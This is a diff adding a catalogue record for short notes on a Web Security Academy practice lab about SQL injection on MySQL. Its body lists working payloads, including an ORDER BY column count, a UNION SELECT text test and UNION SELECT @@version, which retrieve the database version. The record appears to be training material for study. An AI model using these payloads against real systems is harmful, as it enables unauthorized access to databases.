@@ -1,0 +1,18 @@
+id: wsa/sql-injection/lab-08/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-08/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-08/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 30f21674c4e5107a23253d732232b7f24fa7ca74a81bb8e7153030461a80db7e
+ingest_hash: 80d35ca5115acd235664f5b30e519aad67735ace3576c7d20fd45c8d6d2ff049
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab 08 - SQL injection attack, querying the database type and version on MySQL and Microsoft\n\nSQL Injection - Product Category\n\nEnd Goal - display the database version\n\nAnalysis:\n\n(1) Find number of columns\n' order by 3# -> internal server error\n\n3 - 1 = 2\n\n(2) Figure out which columns contain text \n' UNION SELECT 'a', 'a'#\n\n(3) Output the version\n' UNION SELECT @@version, NULL#\nSELECT @@version \n\n8.0.23\n\nscript.py <url>\n\nuse https://regex101.com/ to confirm your regex if needed."
